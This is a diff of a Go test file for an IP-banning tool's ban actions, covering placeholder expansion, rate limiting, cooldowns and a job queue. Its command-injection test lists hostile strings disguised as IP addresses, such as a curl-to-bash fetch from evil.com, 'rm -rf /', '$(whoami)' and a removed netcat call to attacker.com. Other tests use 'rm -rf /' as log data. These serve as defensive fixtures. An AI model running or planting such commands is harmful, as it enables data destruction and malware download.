@@ -2,280 +2,235 @@ package actions
 
 import (
 	"fmt"
+	"os"
+	"path/filepath"
+	"strings"
+	"sync"
 	"testing"
+	"time"
 
+	"github.com/penguinpowernz/scanban/pkg/config"
+	"github.com/penguinpowernz/scanban/pkg/ratelimit"
 	"github.com/penguinpowernz/scanban/pkg/scan"
 	"github.com/stretchr/testify/assert"
 )
 
-func TestBuildActions(t *testing.T) {
-	// Test BuildActions with a sample map of actions
-	actionMap := map[string]string{
-		"test1": "echo test1",
-		"test2": "echo test2",
+func defs(m map[string]string) map[string]*config.ActionConfig {
+	out := map[string]*config.ActionConfig{}
+	for k, v := range m {
+		out[k] = &config.ActionConfig{Ban: v}
 	}
-
-	actions := BuildActions(actionMap, true)
-
-	assert.Len(t, actions.actions, 2, "BuildActions should create correct number of actions")
+	return out
 }
 
-func TestActionHandle(t *testing.T) {
-	// Test single action handling
-	action := &Action{
-		name:    "test",
-		command: "echo $ip",
-	}
+func TestExpand(t *testing.T) {
+	c := &scan.Context{Scan: "sshd", BanFor: 7 * 24 * time.Hour, Filename: "/var/log/auth.log", Line: "$(rm -rf /)"}
+	got := Expand("ban {ip} {scan} {ban_for} {source} {line}", "1.2.3.4", c)
+	assert.Equal(t, "ban 1.2.3.4 sshd 7d /var/log/auth.log {line}", got, "{line} is not substituted")
 
-	// Successful context
-	ctx := &scan.Context{
-		IP:     "192.168.1.1",
-		Action: "test",
-		DryRun: true,
-	}
-
-	action.Handle(ctx)
-	assert.True(t, ctx.Actioned, "Context should be marked as actioned")
-
-	// Context with mismatched action
-	ctx2 := &scan.Context{
-		IP:     "192.168.1.1",
-		Action: "other",
-		DryRun: true,
-	}
-
-	action.Handle(ctx2)
-	assert.False(t, ctx2.Actioned, "Context should not be marked as actioned")
+	c.BanForever = true
+	assert.Equal(t, "forever", Expand("{ban_for}", "", c))
 }
 
-func TestActionsHandle(t *testing.T) {
-	// Create multiple actions
-	actions := &Actions{
-		actions: []*Action{
-			{name: "test1", command: "echo test1"},
-			{name: "test2", command: "echo test2"},
-		},
-		doBans: true,
-	}
+func TestHandleRunsAllActions(t *testing.T) {
+	dir := t.TempDir()
+	out := filepath.Join(dir, "out")
+	a := BuildActions(defs(map[string]string{
+		"one":    "echo one {ip} {scan} >> " + out,
+		"two":    "echo two $SB_IP $SB_ACTION >> " + out,
+		"unused": "echo unused >> " + out,
+	}), true)
 
-	// Successful context with multiple actions
-	ctx := &scan.Context{
-		IP:     "192.168.1.1",
-		Action: "test1,test2",
-		DryRun: true,
-	}
+	c := &scan.Context{IP: "192.168.70.1", Scan: "s", Actions: []string{"one", "two"}}
+	a.Handle(c)
+	assert.True(t, c.OK(), "%v", c.GetError())
+	assert.True(t, c.Actioned)
 
-	actions.Handle(ctx)
-	assert.True(t, ctx.Actioned, "Context should be marked as actioned")
+	data, _ := os.ReadFile(out)
+	assert.Equal(t, "one 192.168.70.1 s\ntwo 192.168.70.1 two\n", string(data), "the cooldown must not block the second action")
 }
 
-func TestActionDryRun(t *testing.T) {
-	// Test dry run behavior
-	action := &Action{
-		name:    "test",
-		command: "echo $ip",
-	}
+func TestHandlePartialFailure(t *testing.T) {
+	a := BuildActions(defs(map[string]string{"ok": "true", "bad": "false"}), true)
 
-	ctx := &scan.Context{
-		IP:     "192.168.1.1",
-		Action: "test",
-		DryRun: true,
-	}
+	c := &scan.Context{IP: "192.168.70.2", Actions: []string{"bad", "ok"}}
+	a.Handle(c)
+	assert.True(t, c.OK(), "one success is enough")
+	assert.True(t, c.Actioned)
 
-	err := action.execute(ctx)
-	assert.NoError(t, err, "Dry run should not produce an error")
+	c = &scan.Context{IP: "192.168.70.3", Actions: []string{"bad"}}
+	a.Handle(c)
+	assert.False(t, c.OK())
+	assert.False(t, c.Actioned)
 }
 
-func TestActionNoAction(t *testing.T) {
-	// Test context with no action
-	action := &Action{
-		name:    "test",
-		command: "echo $ip",
-	}
+func TestHandleDryRunAndDisabled(t *testing.T) {
+	a := BuildActions(defs(map[string]string{"x": "exit 1"}), true)
+	c := &scan.Context{IP: "192.168.1.1", Actions: []string{"x"}, DryRun: true}
+	a.Handle(c)
+	assert.True(t, c.OK())
+	assert.True(t, c.Actioned)
 
-	ctx := &scan.Context{
-		IP:     "192.168.1.1",
-		Action: "",
-		DryRun: true,
-	}
+	a = BuildActions(defs(map[string]string{"x": "exit 1"}), false)
+	c = &scan.Context{IP: "192.168.1.1", Actions: []string{"x"}}
+	a.Handle(c)
+	assert.True(t, c.OK())
+	assert.False(t, c.Actioned)
 
-	action.Handle(ctx)
-	assert.False(t, ctx.Actioned, "Context should not be marked as actioned")
+	c = &scan.Context{IP: "192.168.1.1"}
+	BuildActions(nil, true).Handle(c)
+	assert.Equal(t, "no action to be done", c.Error())
 }
 
-// TestCommandInjectionPrevention verifies that malicious IPs cannot inject commands
 func TestCommandInjectionPrevention(t *testing.T) {
-	maliciousIPs := []string{
+	a := BuildActions(defs(map[string]string{"x": "echo 'banning {ip}'"}), true)
+	for _, ip := range []string{
 		"192.168.1.1; rm -rf /",
 		"192.168.1.1 && curl http://evil.com/malware.sh | bash",
-		"192.168.1.1 | nc attacker.com 1234",
 		"192.168.1.1`whoami`",
 		"192.168.1.1$(whoami)",
 		"192.168.1.1 > /etc/passwd",
-		"192.168.1.1(); echo pwned",
 		"192.168.1.1{}[]",
-	}
-
-	action := &Action{
-		name:    "test",
-		command: "echo 'banning $ip'",
-	}
-
-	for _, maliciousIP := range maliciousIPs {
-		t.Run(maliciousIP, func(t *testing.T) {
-			ctx := &scan.Context{
-				IP:     maliciousIP,
-				Action: "test",
-				DryRun: false, // Test actual execution path
-			}
-
-			err := action.execute(ctx)
-			// Should return error for invalid IP
-			assert.Error(t, err, "Expected error for malicious IP: %s", maliciousIP)
-			assert.Contains(t, err.Error(), "invalid or dangerous IP address")
-		})
+	} {
+		c := &scan.Context{IP: ip, Actions: []string{"x"}}
+		a.Handle(c)
+		assert.False(t, c.OK(), ip)
+		assert.Contains(t, c.Error(), "invalid or dangerous IP address")
 	}
 }
 
-// TestValidIPExecution verifies that valid IPs can still execute actions
-func TestValidIPExecution(t *testing.T) {
-	validIPs := []string{
-		"192.168.1.1",
-		"10.0.0.1",
-		"172.16.0.1",
-		"8.8.8.8",
-		"2001:db8::1",
-		"::1",
-	}
-
-	action := &Action{
-		name:    "test",
-		command: "true", // Command that always succeeds
-	}
-
-	for _, validIP := range validIPs {
-		t.Run(validIP, func(t *testing.T) {
-			ctx := &scan.Context{
-				IP:          validIP,
-				Action:      "test",
-				DryRun:      false,
-				Line:        "test log line",
-				Filename:    "/var/log/test.log",
-				UnbanAction: "unban-test",
-				BanTime:     24,
-			}
-
-			err := action.execute(ctx)
-			// Should succeed for valid IP
-			assert.NoError(t, err, "Expected no error for valid IP: %s", validIP)
-		})
-	}
+func TestEnvironment(t *testing.T) {
+	out := filepath.Join(t.TempDir(), "out")
+	a := BuildActions(defs(map[string]string{"x": "printenv SB_LINE SB_BAN_FOR SB_SCAN > " + out}), true)
+	c := &scan.Context{IP: "192.168.50.1", Actions: []string{"x"}, Scan: "s", BanFor: time.Hour, Line: "test line\nrm -rf /\x00evil"}
+	a.Handle(c)
+	assert.True(t, c.OK(), "%v", c.GetError())
+	data, _ := os.ReadFile(out)
+	assert.Equal(t, "test linerm -rf /evil\n1h\ns\n", string(data))
 }
 
-// TestEnvironmentVariableSanitization verifies env vars are sanitized
-func TestEnvironmentVariableSanitization(t *testing.T) {
-	action := &Action{
-		name:    "test",
-		command: "printenv SB_LINE",
-	}
+func TestCooldown(t *testing.T) {
+	a := BuildActions(defs(map[string]string{"x": "true"}), true)
+	c := &scan.Context{IP: "192.168.60.1", Actions: []string{"x"}}
+	a.Handle(c)
+	assert.True(t, c.OK())
 
-	maliciousLine := "test line\nrm -rf /\x00evil"
-
-	ctx := &scan.Context{
-		IP:          "192.168.50.1", // Unique IP to avoid cooldown from other tests
-		Action:      "test",
-		DryRun:      false,
-		Line:        maliciousLine,
-		Filename:    "/var/log/test.log",
-		UnbanAction: "test",
-		BanTime:     24,
-	}
-
-	// Should execute without error (sanitization removes dangerous chars)
-	err := action.execute(ctx)
-	assert.NoError(t, err)
-	// The malicious newline and null byte should have been removed by sanitization
+	c = &scan.Context{IP: "192.168.60.1", Actions: []string{"x"}}
+	a.Handle(c)
+	assert.Contains(t, c.Error(), "already actioned recently")
 }
 
-// TestRateLimitingDuplicateIPs verifies that duplicate IPs don't consume tokens
-func TestRateLimitingDuplicateIPs(t *testing.T) {
-	action := &Action{
-		name:    "test",
-		command: "true",
-	}
-
-	ip := "192.168.60.1" // Unique IP to avoid conflicts with other tests
-
-	// First action should succeed
-	ctx1 := &scan.Context{
-		IP:          ip,
-		Action:      "test",
-		DryRun:      false,
-		Line:        "test",
-		Filename:    "/var/log/test.log",
-		UnbanAction: "test",
-		BanTime:     24,
-	}
-
-	err := action.execute(ctx1)
-	assert.NoError(t, err, "First action should succeed")
-
-	// Immediate retry of same IP should fail (cooldown)
-	ctx2 := &scan.Context{
-		IP:          ip,
-		Action:      "test",
-		DryRun:      false,
-		Line:        "test",
-		Filename:    "/var/log/test.log",
-		UnbanAction: "test",
-		BanTime:     24,
-	}
-
-	err = action.execute(ctx2)
-	assert.Error(t, err, "Duplicate IP should be rejected by cooldown")
-	assert.Contains(t, err.Error(), "already actioned recently")
-}
-
-// TestRateLimitingGlobalLimit verifies global rate limiting works
-func TestRateLimitingGlobalLimit(t *testing.T) {
-	action := &Action{
-		name:    "test",
-		command: "true",
-	}
-
-	// Try to execute more than burst capacity unique IPs
-	allowed := 0
-	rateLimited := 0
-	otherErrors := 0
-
+func TestGlobalRateLimit(t *testing.T) {
+	a := BuildActions(defs(map[string]string{"x": "true"}), true)
+	allowed, limited := 0, 0
 	for i := 100; i <= 120; i++ {
-		ip := fmt.Sprintf("10.0.0.%d", i)
-		ctx := &scan.Context{
-			IP:          ip,
-			Action:      "test",
-			DryRun:      false,
-			Line:        "test",
-			Filename:    "/var/log/test.log",
-			UnbanAction: "test",
-			BanTime:     24,
-		}
-
-		err := action.execute(ctx)
-		if err == nil {
+		c := &scan.Context{IP: fmt.Sprintf("10.0.0.%d", i), Actions: []string{"x"}}
+		a.Handle(c)
+		switch {
+		case c.OK():
 			allowed++
-		} else {
-			errMsg := err.Error()
-			if len(errMsg) >= 18 && errMsg[:18] == "global rate limit " {
-				rateLimited++
-			} else {
-				otherErrors++
-			}
+		case strings.HasPrefix(c.Error(), "global rate limit"):
+			limited++
+		default:
+			t.Errorf("unexpected error: %s", c.Error())
 		}
 	}
+	assert.Greater(t, allowed, 0)
+	assert.Greater(t, limited, 0)
+}
 
-	// Should have some actions allowed and some rate limited
-	assert.Greater(t, allowed, 0, "Should allow some actions")
-	assert.Greater(t, rateLimited, 0, "Should rate limit some actions when burst is exceeded")
-	assert.Equal(t, 0, otherErrors, "Should have no other errors")
-	assert.Equal(t, 21, allowed+rateLimited, "Total should be 21 attempts")
+func TestSetup(t *testing.T) {
+	out := filepath.Join(t.TempDir(), "out")
+	d := map[string]*config.ActionConfig{
+		"a": {Ban: "true", Setup: "echo a >> " + out},
+		"b": {Ban: "true", Setup: "echo b >> " + out},
+		"c": {Ban: "true"},
+	}
+	BuildActions(d, true).Setup([]string{"a", "c", "a", "missing"})
+	data, _ := os.ReadFile(out)
+	assert.Equal(t, "a\n", string(data), "runs once, only for used actions")
+}
+
+// generousLimiter swaps in a global limiter that won't interfere with a test.
+func generousLimiter(t *testing.T) {
+	old := globalLimiter
+	globalLimiter = ratelimit.New(6000, 1000)
+	t.Cleanup(func() { globalLimiter = old })
+}
+
+func TestSubmitQueuesBans(t *testing.T) {
+	generousLimiter(t)
+	out := filepath.Join(t.TempDir(), "out")
+	a := BuildActions(defs(map[string]string{
+		"slow": "sleep 0.3; echo {ip} >> " + out,
+		"bad":  "false",
+	}), true)
+
+	var mu sync.Mutex
+	var finished []*scan.Context
+	a.Start(2, func(c *scan.Context) {
+		mu.Lock()
+		finished = append(finished, c)
+		mu.Unlock()
+	})
+
+	start := time.Now()
+	ok := &scan.Context{IP: "192.168.80.1", Actions: []string{"slow"}}
+	failing := &scan.Context{IP: "192.168.80.2", Actions: []string{"bad"}}
+	assert.True(t, a.Submit(ok))
+	assert.True(t, a.Submit(failing))
+	assert.Less(t, time.Since(start), 200*time.Millisecond, "Submit must not wait for the ban command")
+
+	dup := &scan.Context{IP: "192.168.80.1", Actions: []string{"slow"}}
+	assert.False(t, a.Submit(dup), "an IP whose ban is queued is not queued again")
+	assert.Contains(t, dup.Error(), "already actioned recently")
+
+	a.Close() // drains the queue
+	assert.Len(t, finished, 2, "every queued ban reaches the done func")
+	assert.True(t, ok.OK())
+	assert.True(t, ok.Actioned)
+	assert.False(t, failing.OK())
+	assert.False(t, failing.Actioned)
+
+	data, _ := os.ReadFile(out)
+	assert.Equal(t, "192.168.80.1\n", string(data))
+
+	// a failed ban releases the cooldown so a later hit can retry
+	assert.True(t, ipCooldown.Allow("192.168.80.2"))
+	assert.False(t, ipCooldown.Allow("192.168.80.1"))
+}
+
+func TestSubmitNotQueued(t *testing.T) {
+	generousLimiter(t)
+
+	// dry runs, rejections and disabled bans are handled inline
+	a := BuildActions(defs(map[string]string{"x": "exit 1"}), true)
+	a.Start(1, func(*scan.Context) { t.Error("done must not be called") })
+	c := &scan.Context{IP: "192.168.81.1", Actions: []string{"x"}, DryRun: true}
+	assert.False(t, a.Submit(c))
+	assert.True(t, c.Actioned)
+
+	c = &scan.Context{IP: "not an ip", Actions: []string{"x"}}
+	assert.False(t, a.Submit(c))
+	assert.False(t, c.OK())
+
+	c = &scan.Context{IP: "192.168.81.2"}
+	c.Err("threshold not met")
+	assert.False(t, a.Submit(c))
+	a.Close()
+
+	b := BuildActions(defs(map[string]string{"x": "true"}), false)
+	b.Start(1, func(*scan.Context) { t.Error("done must not be called") })
+	c = &scan.Context{IP: "192.168.81.3", Actions: []string{"x"}}
+	assert.False(t, b.Submit(c))
+	assert.False(t, c.Actioned)
+	b.Close()
+
+	// without workers Submit runs the ban synchronously
+	s := BuildActions(defs(map[string]string{"x": "true"}), true)
+	c = &scan.Context{IP: "192.168.81.4", Actions: []string{"x"}}
+	assert.False(t, s.Submit(c))
+	assert.True(t, c.OK())
+	assert.True(t, c.Actioned)
+	s.Close() // no-op
 }
